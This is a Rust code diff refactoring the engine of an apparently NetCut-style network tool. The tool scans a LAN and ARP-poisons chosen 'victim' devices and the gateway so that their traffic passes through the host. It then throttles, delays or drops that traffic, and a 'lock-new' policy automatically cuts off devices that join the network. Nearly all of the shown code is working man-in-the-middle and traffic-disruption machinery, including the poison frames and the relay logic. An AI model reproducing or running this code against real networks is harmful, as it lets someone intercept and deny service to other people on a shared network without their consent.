-            while engine.poison_running.load(Ordering::SeqCst) {
-                // A full /24 sweep takes ~9 rounds at 30 per round.
+            while !cancel.load(Ordering::Relaxed) {
                 if tick % 3 == 0 {
-                    engine.scan_round();
+                    engine.scan_round_with(&cap, &cancel);
                 }
-                // mDNS + NetBIOS probes are cheaper; send them less often.
                 if tick % 30 == 0 {
-                    engine.probe_services();
+                    engine.probe_services_with(&cap, &cancel);
                 }
-                // Names arrive a moment after a host first answers ARP.
                 if tick % 5 == 4 {
-                    engine.resolve_names();
+                    engine.resolve_names_with(&cancel);
                 }
                 if tick % 10 == 0 {
                     engine.refresh_gateway_mac();
                 }
                 engine.prune_offline();
                 tick = tick.wrapping_add(1);
-                thread::sleep(Duration::from_millis(700));
+                if !sleep_interruptible(Duration::from_millis(700), &cancel) {
+                    break;
+                }
             }
-        });
+        })
     }
 
     // -- scanning ------------------------------------------------------------
 
-    fn scan_round(&self) {
-        let Some(cap) = self.capture.lock().clone() else {
-            return;
-        };
-
-        let (self_mac, self_ip, prefix) = {
-            let inner = self.inner.lock();
-            let prefix = inner.adapter.as_ref().map(|a| a.prefix).unwrap_or(24);
-            (inner.self_mac, inner.self_ip, prefix)
-        };
-        if self_ip.is_unspecified() || self_mac == [0u8; 6] {
+    fn scan_round_with(&self, cap: &Arc<Capture>, cancel: &AtomicBool) {
+        if cancel.load(Ordering::Relaxed) {
             return;
         }
-
-        let host_bits = 32u32.saturating_sub(prefix as u32).min(16);
-        let host_count = 1u32 << host_bits;
-        let network = u32::from(self_ip) & !(host_count - 1);
-
-        let mut inner = self.inner.lock();
-        let start = inner.scan_cursor.max(1);
-        let mut sent = 0usize;
-
-        for i in 0..SCAN_BATCH as u32 {
-            let host = (start + i) % host_count;
-            if host == 0 {
-                continue; // network address
+        let (self_mac, self_ip, ips) = {
+            let mut inner = self.inner.lock();
+            if inner.self_ip.is_unspecified() || inner.self_mac == [0u8; 6] {
+                return;
             }
-            let target_ip = Ipv4Addr::from(network | host);
-            if target_ip == self_ip {
-                continue;
+            let prefix = inner.prefix();
+            let (ips, next_cursor) =
+                scan_batch_ips(inner.self_ip, prefix, inner.scan_cursor, SCAN_BATCH);
+            inner.scan_cursor = next_cursor;
+            inner.scan_active = true;
+            (inner.self_mac, inner.self_ip, ips)
+        };
+
+        let mut sent = 0usize;
+        for target_ip in ips {
+            if cancel.load(Ordering::Relaxed) {
+                break;
             }
             let frame = net::arp_request(self_mac, self_ip, target_ip);
             if cap.send(&frame).is_ok() {
                 sent += 1;
             }
         }
-
-        inner.scan_cursor = (start + SCAN_BATCH as u32) % host_count.max(1);
-        inner.scan_active = true;
-        drop(inner);
         self.tx.fetch_add(sent as u64, Ordering::Relaxed);
     }
 
-    /// Subnet service discovery via mDNS and NetBIOS node status queries.
-    fn probe_services(&self) {
-        let Some(cap) = self.capture.lock().clone() else {
+    /// Subnet service discovery via mDNS multicast and unicast NetBIOS queries
+    /// to known hosts whose hostname is still missing.
+    fn probe_services_with(&self, cap: &Arc<Capture>, cancel: &AtomicBool) {
+        if cancel.load(Ordering::Relaxed) {
             return;
-        };
-        let (self_mac, self_ip) = {
+        }
+        let (self_mac, self_ip, unnamed_targets) = {
             let inner = self.inner.lock();
-            (inner.self_mac, inner.self_ip)
+            if inner.self_ip.is_unspecified() || inner.self_mac == [0u8; 6] {
+                return;
+            }
+            let targets: Vec<(Mac, Ipv4Addr)> = inner
+                .hosts
+                .values()
+                .filter(|h| !h.is_self && h.online && h.hostname.is_empty())
+                .filter_map(|h| {
+                    let mac = net::parse_mac(&h.mac)?;
+                    let ip = h.ip.parse::<Ipv4Addr>().ok()?;
+                    (!net::is_zero(&mac) && !ip.is_unspecified()).then_some((mac, ip))
+                })
+                .take(128)
+                .collect();
+            (inner.self_mac, inner.self_ip, targets)
         };
 
-        let _ = cap.send(&net::mdns_query(self_mac, self_ip));
-
-        // NetBIOS is per-host on a real LAN. Only subnets small enough to be a
-        // home network are swept; a /16 would mean 65k UDP packets per round.
-        let bits = 32u32.saturating_sub(
-            self.inner
-                .lock()
-                .adapter
-                .as_ref()
-                .map(|a| a.prefix as u32)
-                .unwrap_or(24),
-        );
-        if bits <= 10 {
-            let network = u32::from(self_ip) & !((1u32 << bits) - 1);
-            let hosts = (1u32 << bits).min(256);
-            let mut sent = 0usize;
-            for host in 1..hosts {
-                let target = Ipv4Addr::from(network | host);
-                if target == self_ip {
-                    continue;
-                }
-                if cap
-                    .send(&net::netbios_query(self_mac, self_ip, target, "*"))
-                    .is_ok()
-                {
-                    sent += 1;
-                }
+        let mut sent = 0u64;
+        if cap.send(&net::mdns_query(self_mac, self_ip)).is_ok() {
+            sent += 1;
+        }
+        for (dst_mac, dst_ip) in unnamed_targets {
+            if cancel.load(Ordering::Relaxed) {
+                break;
             }
-            self.tx.fetch_add(sent as u64 + 1, Ordering::Relaxed);
-        } else {
-            self.tx.fetch_add(1, Ordering::Relaxed);
+            if cap
+                .send(&net::netbios_query_to(self_mac, dst_mac, self_ip, dst_ip, "*"))
+                .is_ok()
+            {
+                sent += 1;
+            }
+        }
+        if sent > 0 {
+            self.tx.fetch_add(sent, Ordering::Relaxed);
         }
     }
 
     /// Fills in hostnames from the router's DNS (PTR records).
     ///
-    /// Phones randomize their MAC and ignore NetBIOS, so the DHCP lease name
-    /// published by the gateway's resolver is usually the only name that
-    /// exists. Runs off the engine lock: a slow DNS server must never stall
-    /// packet routing.
-    fn resolve_names(&self) {
+    /// Runs off the engine lock and honors `cancel` so detaching never blocks.
+    fn resolve_names_with(&self, cancel: &AtomicBool) {
+        if cancel.load(Ordering::Relaxed) {
+            return;
+        }
         let (ips, servers) = {
             let mut inner = self.inner.lock();
             if inner.next_name_sweep > Instant::now() {
@@ -580,13 +1186,12 @@ impl Engine {
             }
             let servers = inner.dns_servers.clone();
 
-            // Only hosts we have seen and whose name is still unknown, capped so
-            // one sweep stays cheap on a /16.
             let ips: Vec<Ipv4Addr> = inner
                 .hosts
                 .values()
                 .filter(|h| !h.is_self && h.hostname.is_empty())
                 .filter_map(|h| h.ip.parse::<Ipv4Addr>().ok())
+                .filter(|ip| !ip.is_unspecified())
                 .take(128)
                 .collect();
 
@@ -594,12 +1199,14 @@ impl Engine {
                 inner.next_name_sweep = Instant::now() + Duration::from_secs(30);
                 return;
             }
-            // Back off while a sweep is in flight, then a slower steady state.
             inner.next_name_sweep = Instant::now() + Duration::from_secs(15);
             (ips, servers)
         };
 
-        let names = resolver::resolve_many(&ips, &servers);
+        let names = resolver::resolve_many_cancellable(&ips, &servers, cancel);
+        if cancel.load(Ordering::Relaxed) {
+            return;
+        }
         if !names.is_empty() {
             let mut inner = self.inner.lock();
             for (ip, name) in names {
@@ -616,7 +1223,6 @@ impl Engine {
                     if h.hostname.is_empty() {
                         h.hostname = name.clone();
                     }
-                    // The name often identifies the brand when the MAC is random.
                     if h.vendor == "Unknown" || h.vendor.is_empty() {
                         if let Some(m) = net::parse_mac(&mac) {
                             if let Some(v) = oui::vendor_for(&m, &h.hostname) {
@@ -699,19 +1305,18 @@ impl Engine {
 
     // -- frame handling ------------------------------------------------------
 
-    fn handle_frame(self: &Arc<Self>, frame: &[u8]) {
+    fn handle_frame(self: &Arc<Self>, frame: &[u8], cap: &Arc<Capture>) {
         let Some(eth) = net::parse_eth(frame) else {
             return;
         };
         self.rx.fetch_add(1, Ordering::Relaxed);
-        {
+        let self_mac = {
             let mut inner = self.inner.lock();
             inner.bytes_window += frame.len() as u64;
-        }
+            inner.self_mac
+        };
 
-        // Our own injected frames come back through the capture loop; ignoring
-        // them by source MAC prevents feedback loops.
-        let self_mac = self.inner.lock().self_mac;
+        // Ignore our own injected frames so they never form a feedback loop.
         if eth.src == self_mac {
             return;
         }
@@ -720,8 +1325,6 @@ impl Engine {
             net::ETHERTYPE_ARP => {
                 if let Some(arp) = net::parse_arp(&frame[eth.payload_offset..]) {
                     self.learn_arp(&arp, &eth);
-                    // The sweep reply also gives us the L2 address for a host
-                    // we may need to forward to.
                 }
             }
             net::ETHERTYPE_IPV4 => {
@@ -729,6 +1332,8 @@ impl Engine {
                 let Some(ip) = net::parse_ipv4(payload) else {
                     return;
                 };
+                // Keep active hosts marked online when they transmit IPv4 traffic.
+                self.mark_host_seen_by_mac(&eth.src);
                 // The IP total length is authoritative; anything past it is
                 // Ethernet padding and must not be parsed as a UDP datagram.
                 let end = ip.total_len.min(payload.len()).max(ip.header_len);
@@ -736,20 +1341,35 @@ impl Engine {
                 if ip.proto == 17 {
                     self.inspect_udp(&payload[ip.header_len..], &eth, &ip);
                 }
-                self.route_frame(frame, &eth, &ip);
+                self.route_frame(frame, &eth, &ip, cap);
             }
             _ => {}
         }
     }
 
-    fn learn_arp(&self, arp: &net::ArpView, eth: &net::EthView) {
+    fn mark_host_seen_by_mac(&self, mac: &Mac) {
+        let key = net::mac_to_string(mac);
+        let now = now_ms();
+        let mut inner = self.inner.lock();
+        if let Some(h) = inner.hosts.get_mut(&key) {
+            if !h.online || now.saturating_sub(h.last_seen_ms) >= 2_000 {
+                h.online = true;
+                h.last_seen_ms = now;
+            }
+        }
+    }
+
+    fn learn_arp(&self, arp: &net::ArpView, _eth: &net::EthView) {
         if net::is_zero(&arp.sender_mac) || !net::is_unicast(&arp.sender_mac) {
             return;
         }
-        if arp.sender_ip.is_unspecified() || arp.sender_ip.is_loopback() {
+        if arp.sender_ip.is_unspecified()
+            || arp.sender_ip.is_loopback()
+            || arp.sender_ip.is_broadcast()
+            || arp.sender_ip.is_multicast()
+        {
             return;
         }
-        // Ignore frames spoofing our own address.
         let (self_ip, self_mac) = {
             let inner = self.inner.lock();
             (inner.self_ip, inner.self_mac)
@@ -761,7 +1381,8 @@ impl Engine {
         let ip_str = arp.sender_ip.to_string();
         let mac_str = net::mac_to_string(&arp.sender_mac);
 
-        // Gateway discovery: first ARP from the gateway IP wins.
+        // Gateway discovery & gateway-protection anomaly logging.
+        let mut defend_alert: Option<String> = None;
         {
             let mut inner = self.inner.lock();
             if arp.sender_ip == inner.gateway_ip && inner.gateway_mac != arp.sender_mac {
@@ -769,12 +1390,24 @@ impl Engine {
                 if !pinned {
                     inner.gateway_mac = arp.sender_mac;
                     inner.gateway_mac_known = true;
+                } else {
+                    let now = Instant::now();
+                    let should_log = inner
+                        .defend_log_times
+                        .get(&mac_str)
+                        .is_none_or(|t| now.duration_since(*t) >= DEFEND_LOG_COOLDOWN);
+                    if should_log {
+                        inner.defend_log_times.insert(mac_str.clone(), now);
+                        defend_alert = Some(net::mac_to_string(&inner.gateway_mac));
+                    }
                 }
             }
         }
+        if let Some(pinned_mac) = defend_alert {
+            store::log_event("defend", &mac_str, &ip_str, &pinned_mac);
+        }
 
         self.touch_host(&ip_str, &mac_str, 0);
-        let _ = eth;
     }
 
     fn inspect_udp(self: &Arc<Self>, udp_payload: &[u8], eth: &net::EthView, ip: &net::IpView) {
@@ -827,159 +1460,36 @@ impl Engine {
         }
     }
 
-    /// The user-space NAT: rewrite L2 and re-inject. This is where the token
-    /// bucket decides whether a frame continues or is dropped.
-    fn route_frame(self: &Arc<Self>, frame: &[u8], eth: &net::EthView, ip: &net::IpView) {
-        let Some(cap) = self.capture.lock().clone() else {
-            return;
-        };
-
-        // A promiscuous capture sees traffic between two other hosts. Only
-        // frames aimed at this machine (or group traffic) are ours to forward.
-        let self_mac_now = self.inner.lock().self_mac;
-        if eth.dst != self_mac_now && !net::is_group(&eth.dst) {
-            return;
-        }
-
-        let (
-            self_mac,
-            gw_mac,
-            gw_known,
-            outbound_target,
-            forward,
-            drop_it,
-        ) = {
+    /// User-space L2 frame relay: applies token-bucket rate limiting and latency queues.
+    fn route_frame(
+        self: &Arc<Self>,
+        frame: &[u8],
+        eth: &net::EthView,
+        ip: &net::IpView,
+        cap: &Arc<Capture>,
+    ) {
+        let action = {
             let mut inner = self.inner.lock();
-            let link_bps = inner.link_bps;
-            let src_mac = net::mac_to_string(&eth.src);
-            let dst_ip = ip.dst.to_string();
-
-            let mut outbound_target: Option<String> = None;
-            let mut forward = false;
-            let mut drop_it = false;
-
-            if let Some(target) = inner.targets.get_mut(&src_mac) {
-                if target.active {
-                    // Victim -> us -> gateway
-                    target.shaper.refill(link_bps);
-                    if target.shaper.speed == 0 {
-                        drop_it = true;
-                    } else if target.shaper.admit(frame.len(), false) {
-                        forward = true;
-                    } else {
-                        drop_it = true;
-                    }
-                    outbound_target = Some(src_mac.clone());
-                }
-            }
-
-            if !forward && !drop_it {
-                // Gateway (or any host) -> victim
-                let victim_mac = inner
-                    .hosts
-                    .values()
-                    .find(|h| h.ip == dst_ip)
-                    .map(|h| h.mac.clone());
-                if let Some(vmac) = victim_mac {
-                    if let Some(target) = inner.targets.get_mut(&vmac) {
-                        if target.active {
-                            target.shaper.refill(link_bps);
-                            if target.shaper.speed == 0 {
-                                drop_it = true;
-                            } else if target.shaper.admit(frame.len(), true) {
-                                forward = true;
-                                outbound_target = Some(vmac);
-                            } else {
-                                drop_it = true;
-                            }
-                        }
-                    }
-                }
-            }
-
-            (
-                inner.self_mac,
-                inner.gateway_mac,
-                inner.gateway_mac_known,
-                outbound_target,
-                forward,
-                drop_it,
-            )
+            inner.decide_route(frame, eth, ip, Instant::now())
         };
 
-        let Some(victim_key) = outbound_target else {
-            return;
-        };
-
-        if drop_it {
-            self.dropped.fetch_add(1, Ordering::Relaxed);
-            return;
-        }
-        if !forward {
-            return;
-        }
-
-        // Determine the destination MAC for the rewritten frame.
-        let src_is_victim = victim_key.eq_ignore_ascii_case(&net::mac_to_string(&eth.src));
-        let mut out = frame.to_vec();
-
-        if src_is_victim {
-            // Outbound: to the gateway (we are the L2 next hop).
-            if !gw_known {
+        match action {
+            RouteAction::Ignore => {}
+            RouteAction::Drop => {
                 self.dropped.fetch_add(1, Ordering::Relaxed);
-                return;
             }
-            net::rewrite_eth(&mut out, gw_mac, self_mac);
-        } else {
-            // Inbound: to the victim.
-            let Some(vmac) = net::parse_mac(&victim_key) else {
-                return;
-            };
-            net::rewrite_eth(&mut out, vmac, self_mac);
-
-            // Lag switch: hold the frame briefly before release.
-            let lag = {
-                let inner = self.inner.lock();
-                inner
-                    .targets
-                    .get(&victim_key)
-                    .map(|t| t.shaper.lag_in_ms)
-                    .unwrap_or(0)
-            };
-            if lag > 0 {
-                let mut inner = self.inner.lock();
-                if let Some(t) = inner.targets.get_mut(&victim_key) {
-                    let deadline = Instant::now() + Duration::from_millis(lag as u64);
-                    t.shaper.queue_in.push_back((out, deadline));
-                    drop(inner);
-                    return;
+            RouteAction::Queued { overflow_dropped } => {
+                if overflow_dropped > 0 {
+                    self.dropped.fetch_add(overflow_dropped, Ordering::Relaxed);
                 }
             }
-        }
-
-        // Outbound lag.
-        if src_is_victim {
-            let lag = {
-                let inner = self.inner.lock();
-                inner
-                    .targets
-                    .get(&victim_key)
-                    .map(|t| t.shaper.lag_out_ms)
-                    .unwrap_or(0)
-            };
-            if lag > 0 {
-                let mut inner = self.inner.lock();
-                if let Some(t) = inner.targets.get_mut(&victim_key) {
-                    let deadline = Instant::now() + Duration::from_millis(lag as u64);
-                    t.shaper.queue_out.push_back((out, deadline));
-                    drop(inner);
-                    return;
+            RouteAction::SendNow { dst_mac, src_mac } => {
+                let mut out = frame.to_vec();
+                net::rewrite_eth(&mut out, dst_mac, src_mac);
+                if cap.send(&out).is_ok() {
+                    self.tx.fetch_add(1, Ordering::Relaxed);
                 }
             }
-        }
-
-        if cap.send(&out).is_ok() {
-            self.tx.fetch_add(1, Ordering::Relaxed);
         }
     }
 
@@ -987,6 +1497,7 @@ impl Engine {
     fn flush_queues(&self, cap: &Arc<Capture>) {
         let now = Instant::now();
         let mut due: Vec<Vec<u8>> = Vec::new();
+        let mut overflow: u64 = 0;
         {
             let mut inner = self.inner.lock();
             for target in inner.targets.values_mut() {
@@ -1008,14 +1519,18 @@ impl Engine {
                         break;
                     }
                 }
-                // Bound the queues so a long outage cannot exhaust memory.
-                while target.shaper.queue_in.len() > 4096 {
+                while target.shaper.queue_in.len() > MAX_LAG_QUEUE {
                     target.shaper.queue_in.pop_front();
+                    overflow += 1;
                 }
-                while target.shaper.queue_out.len() > 4096 {
+                while target.shaper.queue_out.len() > MAX_LAG_QUEUE {
                     target.shaper.queue_out.pop_front();
+                    overflow += 1;
                 }
             }
+        }
+        if overflow > 0 {
+            self.dropped.fetch_add(overflow, Ordering::Relaxed);
         }
         for f in due {
             if cap.send(&f).is_ok() {
@@ -1027,10 +1542,7 @@ impl Engine {
     // -- poisoning -----------------------------------------------------------
 
     /// One poison round for every active target, in both directions.
-    fn poison_round(&self) {
-        let Some(cap) = self.capture.lock().clone() else {
-            return;
-        };
+    fn sync_targets_round(&self, cap: &Arc<Capture>) {
         let (gw_ip, gw_mac, gw_known, self_mac) = {
             let inner = self.inner.lock();
             (inner.gateway_ip, inner.gateway_mac, inner.gateway_mac_known, inner.self_mac)
@@ -1071,21 +1583,59 @@ impl Engine {
         }
     }
 
-    /// Best-effort un-poison so the victim regains normal connectivity.
-    fn restore_all(&self) {
-        let Some(cap) = self.capture.lock().clone() else {
+    fn sync_one_target(&self, cap: &Arc<Capture>, mac: &str, ip: &str) {
+        let (gw_ip, gw_mac, gw_known, self_mac) = {
+            let inner = self.inner.lock();
+            (
+                inner.gateway_ip,
+                inner.gateway_mac,
+                inner.gateway_mac_known,
+                inner.self_mac,
+            )
+        };
+        if !gw_known || gw_ip.is_unspecified() {
+            return;
+        }
+        let Some(vmac) = net::parse_mac(mac) else {
             return;
         };
-        let (gw_ip, gw_mac, gw_known, targets) = {
-            let inner = self.inner.lock();
+        let Ok(vip) = ip.parse::<Ipv4Addr>() else {
+            return;
+        };
+        if vip.is_unspecified() || vmac == [0u8; 6] {
+            return;
+        }
+        let _ = cap.send(&net::arp_poison(self_mac, gw_ip, vmac, vip));
+        let _ = cap.send(&net::arp_poison(self_mac, vip, gw_mac, gw_ip));
+        self.tx.fetch_add(2, Ordering::Relaxed);
+    }
+
+    fn restore_all_with(&self, cap: &Arc<Capture>) {
+        let (gw_ip, gw_mac, gw_known, targets, queued) = {
+            let mut inner = self.inner.lock();
+            let mut queued = Vec::new();
+            for t in inner.targets.values_mut() {
+                queued.extend(t.shaper.drain_queued_frames());
+            }
             let targets: Vec<(String, String)> = inner
                 .targets
                 .iter()
                 .filter(|(_, t)| t.active)
                 .map(|(mac, t)| (t.ip.clone(), mac.clone()))
                 .collect();
-            (inner.gateway_ip, inner.gateway_mac, inner.gateway_mac_known, targets)
+            (
+                inner.gateway_ip,
+                inner.gateway_mac,
+                inner.gateway_mac_known,
+                targets,
+                queued,
+            )
         };
+        for f in queued {
+            if cap.send(&f).is_ok() {
+                self.tx.fetch_add(1, Ordering::Relaxed);
+            }
+        }
         if !gw_known {
             return;
         }
@@ -1107,18 +1657,23 @@ impl Engine {
     // -- host table ----------------------------------------------------------
 
     fn touch_host(&self, ip: &str, mac: &str, rtt: u32) {
+        let Some(parsed_mac) = net::parse_mac(mac) else {
+            return;
+        };
+        let mac_key = net::mac_to_string(&parsed_mac);
+        let valid_ip = is_valid_host_ip(ip);
+
         let mut inner = self.inner.lock();
 
-        let is_new = !inner.hosts.contains_key(mac);
+        let is_new = !inner.hosts.contains_key(&mac_key);
         if is_new {
+            if !valid_ip {
+                return;
+            }
             inner.next_name_sweep = Instant::now();
-            let parsed = net::parse_mac(mac);
-            let hostname = store::cached_hostname(mac).unwrap_or_default();
+            let hostname = store::cached_hostname(&mac_key).unwrap_or_default();
 
-            // A randomized MAC has no manufacturer anywhere, so the hostname a
-            // device announced is the strongest evidence available.
-            let vendor = parsed
-                .and_then(|m| oui::vendor_for(&m, &hostname))
+            let vendor = oui::vendor_for(&parsed_mac, &hostname)
                 .unwrap_or_else(|| "Unknown".to_string());
 
             let kind = if vendor == "Unknown" {
@@ -1127,14 +1682,15 @@ impl Engine {
                 oui::device_kind(&vendor)
             };
 
-            let is_gateway = ip == inner.gateway_ip.to_string();
-            let is_self = mac.eq_ignore_ascii_case(&net::mac_to_string(&inner.self_mac));
+            let ip_addr = ip.parse::<Ipv4Addr>().unwrap_or(Ipv4Addr::UNSPECIFIED);
+            let is_gateway = ip_addr == inner.gateway_ip && !inner.gateway_ip.is_unspecified();
+            let is_self = parsed_mac == inner.self_mac || ip_addr == inner.self_ip;
 
             inner.hosts.insert(
-                mac.to_string(),
+                mac_key.clone(),
                 Host {
                     ip: ip.to_string(),
-                    mac: mac.to_string(),
+                    mac: mac_key.clone(),
                     hostname,
                     vendor,
                     kind: kind.to_string(),
@@ -1150,56 +1706,59 @@ impl Engine {
                 },
             );
 
-            // Lock-new-users: automatically isolate any newly detected host
-            // that joins the network while the lock policy is active.
-            if inner.lock_new && !inner.known_before_lock.contains(mac) {
+            // Lock-new policy: isolate newly detected LAN hosts automatically,
+            // while ALWAYS refusing to touch the gateway or this machine.
+            if inner.lock_new
+                && !is_gateway
+                && !is_self
+                && !inner.known_before_lock.contains(&mac_key)
+            {
+                let link_bps = inner.link_bps;
                 let ip_owned = ip.to_string();
-                let mac_owned = mac.to_string();
                 inner.targets.insert(
-                    mac_owned.clone(),
+                    mac_key.clone(),
                     Target {
                         ip: ip_owned.clone(),
-                        shaper: {
-                            let mut s = Shaper::new();
-                            s.speed = 0;
-                            s
-                        },
+                        ip_addr,
+                        mac_bytes: parsed_mac,
+                        shaper: Shaper::new_with_speed(0, link_bps, Instant::now()),
                         active: true,
                     },
                 );
                 drop(inner);
-                store::log_event("lock_new", &mac_owned, &ip_owned, "blocked on join");
+                if let Some(cap) = self.active_capture() {
+                    self.sync_one_target(&cap, &mac_key, &ip_owned);
+                }
+                store::log_event("lock_new", &mac_key, &ip_owned, "blocked on join");
                 return;
             }
-        } else {
-            if let Some(h) = inner.hosts.get_mut(mac) {
-                h.online = true;
-                h.last_seen_ms = now_ms();
-                if !ip.is_empty() && h.ip != ip {
-                    h.ip = ip.to_string();
-                }
-                if rtt > 0 {
-                    h.rtt_ms = rtt;
-                }
-                // A name can learn the vendor once the row already exists.
-                if h.vendor == "Unknown" && !h.hostname.is_empty() {
-                    if let Some(m) = net::parse_mac(mac) {
-                        if let Some(v) = oui::vendor_for(&m, &h.hostname) {
-                            let kind = oui::device_kind(&v).to_string();
-                            h.vendor = v;
-                            if h.kind == "device" {
-                                h.kind = kind;
-                            }
-                        }
+        } else if let Some(h) = inner.hosts.get_mut(&mac_key) {
+            h.online = true;
+            h.last_seen_ms = now_ms();
+            if valid_ip && h.ip != ip {
+                h.ip = ip.to_string();
+            }
+            if rtt > 0 {
+                h.rtt_ms = rtt;
+            }
+            if h.vendor == "Unknown" && !h.hostname.is_empty() {
+                if let Some(v) = oui::vendor_for(&parsed_mac, &h.hostname) {
+                    let kind = oui::device_kind(&v).to_string();
+                    h.vendor = v;
+                    if h.kind == "device" {
+                        h.kind = kind;
                     }
                 }
             }
         }
 
-        // Keep target IPs in sync.
-        if let Some(t) = inner.targets.get_mut(mac) {
-            if !ip.is_empty() {
+        // Keep target IPs in sync (never clobbering with 0.0.0.0).
+        if valid_ip {
+            if let Some(t) = inner.targets.get_mut(&mac_key) {
                 t.ip = ip.to_string();
+                if let Ok(v4) = ip.parse::<Ipv4Addr>() {
+                    t.ip_addr = v4;
+                }
             }
         }
     }
@@ -1208,33 +1767,39 @@ impl Engine {
         if hostname.is_empty() {
             return;
         }
-        store::remember_hostname(mac, hostname);
+        let Some(parsed_mac) = net::parse_mac(mac) else {
+            return;
+        };
+        let mac_key = net::mac_to_string(&parsed_mac);
+        let valid_ip = is_valid_host_ip(ip);
+
+        store::remember_hostname(&mac_key, hostname);
         let mut inner = self.inner.lock();
-        if let Some(h) = inner.hosts.get_mut(mac) {
+        if let Some(h) = inner.hosts.get_mut(&mac_key) {
             // Do not let a late, worse answer overwrite a good name.
             if h.hostname.is_empty() {
                 h.hostname = hostname.to_string();
             }
-            if !ip.is_empty() {
+            if valid_ip && h.ip != ip {
                 h.ip = ip.to_string();
             }
             if h.vendor == "Unknown" || h.vendor.is_empty() {
-                if let Some(m) = net::parse_mac(mac) {
-                    if let Some(v) = oui::vendor_for(&m, hostname) {
-                        let kind = oui::device_kind(&v).to_string();
-                        h.vendor = v;
-                        if h.kind == "device" {
-                            h.kind = kind;
-                        }
+                if let Some(v) = oui::vendor_for(&parsed_mac, hostname) {
+                    let kind = oui::device_kind(&v).to_string();
+                    h.vendor = v;
+                    if h.kind == "device" {
+                        h.kind = kind;
                     }
                 }
             }
-        } else {
+        } else if valid_ip {
             drop(inner);
-            self.touch_host(ip, mac, 0);
+            self.touch_host(ip, &mac_key, 0);
             let mut inner = self.inner.lock();
-            if let Some(h) = inner.hosts.get_mut(mac) {
-                h.hostname = hostname.to_string();
+            if let Some(h) = inner.hosts.get_mut(&mac_key) {
+                if h.hostname.is_empty() {
+                    h.hostname = hostname.to_string();
+                }
             }
         }
     }
@@ -1310,106 +1875,90 @@ impl Engine {
         inner.window_start = Instant::now();
     }
 
+    fn apply_target_transition(&self, mutation: TargetMutation, kind: &str) {
+        let cap = self.active_capture();
+        match mutation.transition {
+            TargetTransition::Activated => {
+                if let Some(cap) = cap {
+                    self.sync_one_target(&cap, &mutation.canonical_mac, &mutation.host_ip);
+                }
+            }
+            TargetTransition::Deactivated {
+                target,
+                queued_frames,
+            } => {
+                if let Some(cap) = cap {
+                    for f in queued_frames {
+                        if cap.send(&f).is_ok() {
+                            self.tx.fetch_add(1, Ordering::Relaxed);
+                        }
+                    }
+                    self.restore_one_with(&cap, &mutation.canonical_mac, &target);
+                }
+            }
+            TargetTransition::Updated | TargetTransition::Unchanged => {}
+        }
+        store::log_event(
+            kind,
+            &mutation.canonical_mac,
+            &mutation.host_ip,
+            &mutation.detail,
+        );
+    }
+
     pub fn set_speed(&self, mac: &str, speed: u8) -> Result<(), String> {
         if !self.is_attached() {
             return Err("Not attached to an adapter".into());
         }
-        let speed = speed.min(100);
-        let mut inner = self.inner.lock();
-
-        let host = inner
-            .hosts
-            .get(mac)
-            .cloned()
-            .ok_or_else(|| format!("Unknown device {mac}"))?;
-        if host.is_gateway {
-            return Err("Refusing to throttle the gateway".into());
-        }
-        if host.is_self {
-            return Err("Refusing to throttle this device".into());
-        }
-
-        match inner.targets.get_mut(mac) {
-            Some(t) => {
-                t.shaper.speed = speed;
-                t.shaper.tokens_in = 0.0;
-                t.shaper.tokens_out = 0.0;
-                t.shaper.last_tick = Instant::now();
-                t.active = speed < 100 || t.shaper.lag_in_ms > 0 || t.shaper.lag_out_ms > 0;
-                if !t.active {
-                    t.shaper.queue_in.clear();
-                    t.shaper.queue_out.clear();
-                }
-                t.ip = host.ip.clone();
-            }
-            None => {
-                let mut shaper = Shaper::new();
-                shaper.speed = speed;
-                inner.targets.insert(
-                    mac.to_string(),
-                    Target {
-                        ip: host.ip.clone(),
-                        shaper,
-                        active: speed < 100,
-                    },
-                );
-            }
-        }
-
-        drop(inner);
-        store::log_event("speed", mac, &host.ip, &format!("{speed}%"));
+        let mutation = {
+            let mut inner = self.inner.lock();
+            inner.apply_speed_change(mac, speed, Instant::now())?
+        };
+        self.apply_target_transition(mutation, "speed");
         Ok(())
     }
 
-    pub fn set_lag(&self, mac: &str, inbound: Option<u32>, outbound: Option<u32>) -> Result<(), String> {
+    pub fn set_lag(
+        &self,
+        mac: &str,
+        inbound: Option<u32>,
+        outbound: Option<u32>,
+    ) -> Result<(), String> {
         if !self.is_attached() {
             return Err("Not attached to an adapter".into());
         }
-        let mut inner = self.inner.lock();
-        let host = inner
-            .hosts
-            .get(mac)
-            .cloned()
-            .ok_or_else(|| format!("Unknown device {mac}"))?;
-
-        let entry = inner.targets.entry(mac.to_string()).or_insert_with(|| Target {
-            ip: host.ip.clone(),
-            shaper: Shaper::new(),
-            active: false,
-        });
-        if let Some(v) = inbound {
-            entry.shaper.lag_in_ms = v.min(5000);
-        }
-        if let Some(v) = outbound {
-            entry.shaper.lag_out_ms = v.min(5000);
-        }
-        entry.active = entry.shaper.speed < 100
-            || entry.shaper.lag_in_ms > 0
-            || entry.shaper.lag_out_ms > 0;
-        if !entry.active {
-            entry.shaper.queue_in.clear();
-            entry.shaper.queue_out.clear();
-        }
-        let detail = format!("in={}ms out={}ms", entry.shaper.lag_in_ms, entry.shaper.lag_out_ms);
-        drop(inner);
-        store::log_event("lag", mac, &host.ip, &detail);
+        let mutation = {
+            let mut inner = self.inner.lock();
+            inner.apply_lag_change(mac, inbound, outbound, Instant::now())?
+        };
+        self.apply_target_transition(mutation, "lag");
         Ok(())
     }
 
     pub fn reset_target(&self, mac: &str) -> Result<(), String> {
-        let mut inner = self.inner.lock();
-        if let Some(t) = inner.targets.remove(mac) {
-            drop(inner);
-            self.restore_one(mac, &t);
-            store::log_event("restore", mac, &t.ip, "reset");
+        let canonical = net::parse_mac(mac)
+            .map(|m| net::mac_to_string(&m))
+            .unwrap_or_else(|| mac.to_uppercase());
+        let removed = {
+            let mut inner = self.inner.lock();
+            inner.targets.remove(&canonical)
+        };
+        if let Some(mut t) = removed {
+            let queued = t.shaper.drain_queued_frames();
+            if let Some(cap) = self.active_capture() {
+                for f in queued {
+                    if cap.send(&f).is_ok() {
+                        self.tx.fetch_add(1, Ordering::Relaxed);
+                    }
+                }
+                self.restore_one_with(&cap, &canonical, &t);
+            }
+            store::log_event("restore", &canonical, &t.ip, "reset");
         }
         Ok(())
     }
 
-    fn restore_one(&self, mac: &str, target: &Target) {
-        let Some(cap) = self.capture.lock().clone() else {
-            return;
-        };
+    fn restore_one_with(&self, cap: &Arc<Capture>, mac: &str, target: &Target) {
         let (gw_ip, gw_mac, gw_known) = {
             let inner = self.inner.lock();
             (inner.gateway_ip, inner.gateway_mac, inner.gateway_mac_known)
